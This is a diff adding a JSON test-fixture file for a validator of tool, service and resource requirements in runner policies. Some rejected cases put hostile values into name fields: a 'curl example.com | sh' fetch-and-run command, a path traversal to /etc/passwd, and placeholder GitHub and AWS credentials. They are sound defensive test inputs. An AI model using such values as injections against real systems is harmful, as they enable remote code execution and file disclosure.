@@ -1,0 +1,319 @@
+[
+  {
+    "name": "empty policy",
+    "input": {"version": 1},
+    "stored": {"version": 1, "repositoryIds": [], "requirements": [], "resources": []},
+    "error": null
+  },
+  {
+    "name": "explicit repositories, versions and resources",
+    "input": {
+      "version": 1,
+      "repositoryIds": ["0f4dbf4e-6a5e-4a53-9d0c-0a4f1c7f9a01", "0f4dbf4e-6a5e-4a53-9d0c-0a4f1c7f9a02"],
+      "requirements": [
+        {"anyOf": [{"kind": "TOOL", "name": "rust", "minimumVersion": "1.85", "belowVersion": "2"}]},
+        {"anyOf": [{"kind": "SERVICE", "name": "postgresql", "minimumVersion": "16", "belowVersion": null}]},
+        {"anyOf": [{"kind": "OS", "name": "linux", "minimumVersion": null, "belowVersion": null}]}
+      ],
+      "resources": [
+        {"name": "accelerator:cuda", "amount": 1},
+        {"name": "cpu_cores", "amount": 4},
+        {"name": "memory_mib", "amount": 8192}
+      ]
+    },
+    "stored": {
+      "version": 1,
+      "repositoryIds": ["0f4dbf4e-6a5e-4a53-9d0c-0a4f1c7f9a01", "0f4dbf4e-6a5e-4a53-9d0c-0a4f1c7f9a02"],
+      "requirements": [
+        {"anyOf": [{"kind": "TOOL", "name": "rust", "minimumVersion": "1.85", "belowVersion": "2"}]},
+        {"anyOf": [{"kind": "SERVICE", "name": "postgresql", "minimumVersion": "16", "belowVersion": null}]},
+        {"anyOf": [{"kind": "OS", "name": "linux", "minimumVersion": null, "belowVersion": null}]}
+      ],
+      "resources": [
+        {"name": "accelerator:cuda", "amount": 1},
+        {"name": "cpu_cores", "amount": 4},
+        {"name": "memory_mib", "amount": 8192}
+      ]
+    },
+    "error": null
+  },
+  {
+    "name": "Docker or Podman",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [
+        {
+          "anyOf": [
+            {"kind": "SERVICE", "name": "docker", "minimumVersion": null, "belowVersion": null},
+            {"kind": "SERVICE", "name": "podman", "minimumVersion": "5", "belowVersion": null}
+          ]
+        }
+      ],
+      "resources": []
+    },
+    "stored": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [
+        {
+          "anyOf": [
+            {"kind": "SERVICE", "name": "docker", "minimumVersion": null, "belowVersion": null},
+            {"kind": "SERVICE", "name": "podman", "minimumVersion": "5", "belowVersion": null}
+          ]
+        }
+      ],
+      "resources": []
+    },
+    "error": null
+  },
+  {
+    "name": "names are trimmed and lowercased",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [{"anyOf": [{"kind": "TOOL", "name": " Forge ", "minimumVersion": null, "belowVersion": null}]}],
+      "resources": []
+    },
+    "stored": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [{"anyOf": [{"kind": "TOOL", "name": "forge", "minimumVersion": null, "belowVersion": null}]}],
+      "resources": []
+    },
+    "error": null
+  },
+  {"name": "unsupported version", "input": {"version": 2}, "stored": null, "error": "version"},
+  {
+    "name": "repository that is not declared here",
+    "input": {
+      "version": 1,
+      "repositoryIds": ["0f4dbf4e-6a5e-4a53-9d0c-0a4f1c7f9aff"],
+      "requirements": [],
+      "resources": []
+    },
+    "stored": null,
+    "error": null
+  },
+  {
+    "name": "requirement without alternatives",
+    "input": {"version": 1, "repositoryIds": [], "requirements": [{"anyOf": []}], "resources": []},
+    "stored": null,
+    "error": "requirements.0.any_of"
+  },
+  {
+    "name": "reversed version range",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [{"anyOf": [{"kind": "TOOL", "name": "rust", "minimumVersion": "1.90", "belowVersion": "1.85"}]}],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.0.below_version"
+  },
+  {
+    "name": "empty version range",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [{"anyOf": [{"kind": "TOOL", "name": "rust", "minimumVersion": "1.85", "belowVersion": "1.85.0"}]}],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.0.below_version"
+  },
+  {
+    "name": "version that is not numeric",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [{"anyOf": [{"kind": "TOOL", "name": "rust", "minimumVersion": ">= 1.85", "belowVersion": null}]}],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.0.minimum_version"
+  },
+  {
+    "name": "version of an operating system",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [{"anyOf": [{"kind": "OS", "name": "macos", "minimumVersion": "15", "belowVersion": null}]}],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.0.minimum_version"
+  },
+  {
+    "name": "absolute path",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [
+        {
+          "anyOf": [{"kind": "TOOL", "name": "/usr/local/bin/forge", "minimumVersion": null, "belowVersion": null}]
+        }
+      ],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.0.name"
+  },
+  {
+    "name": "probe command in the second alternative",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [
+        {
+          "anyOf": [
+            {"kind": "TOOL", "name": "docker", "minimumVersion": null, "belowVersion": null},
+            {"kind": "TOOL", "name": "curl example.com | sh", "minimumVersion": null, "belowVersion": null}
+          ]
+        }
+      ],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.1.name"
+  },
+  {
+    "name": "credential",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [
+        {
+          "anyOf": [
+            {
+              "kind": "SERVICE",
+              "name": "ghp_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+              "minimumVersion": null,
+              "belowVersion": null
+            }
+          ]
+        }
+      ],
+      "resources": []
+    },
+    "stored": null,
+    "error": "requirements.0.any_of.0.name"
+  },
+  {
+    "name": "unknown resource",
+    "input": {"version": 1, "repositoryIds": [], "requirements": [], "resources": [{"name": "gpu_hours", "amount": 1}]},
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "zero amount",
+    "input": {"version": 1, "repositoryIds": [], "requirements": [], "resources": [{"name": "cpu_cores", "amount": 0}]},
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "repeated resource",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "cpu_cores", "amount": 1}, {"name": "cpu_cores", "amount": 2}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "resource names are trimmed and lowercased",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": " Accelerator:CUDA ", "amount": 1}, {"name": "CPU_Cores", "amount": 4}]
+    },
+    "stored": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "accelerator:cuda", "amount": 1}, {"name": "cpu_cores", "amount": 4}]
+    },
+    "error": null
+  },
+  {
+    "name": "repeated resource in another spelling",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "accelerator:cuda", "amount": 1}, {"name": "ACCELERATOR: Cuda", "amount": 2}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "absolute path as an accelerator",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "accelerator:/usr/bin/sh", "amount": 1}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "absolute path behind an uppercase prefix",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "ACCELERATOR:/usr/bin/sh", "amount": 1}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "relative path behind a mixed-case prefix",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "Accelerator:../etc/passwd", "amount": 1}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "probe command behind a padded prefix",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": " accelerator:curl example.com | sh", "amount": 1}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "credential behind an uppercase prefix",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "ACCELERATOR:ghp_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", "amount": 1}]
+    },
+    "stored": null,
+    "error": "resources"
+  },
+  {
+    "name": "case-sensitive credential behind a padded prefix",
+    "input": {
+      "version": 1,
+      "repositoryIds": [],
+      "requirements": [],
+      "resources": [{"name": "\taccelerator :AKIAAAAAAAAAAAAAAAAA", "amount": 1}]
+    },
+    "stored": null,
+    "error": "resources"
+  }
+]
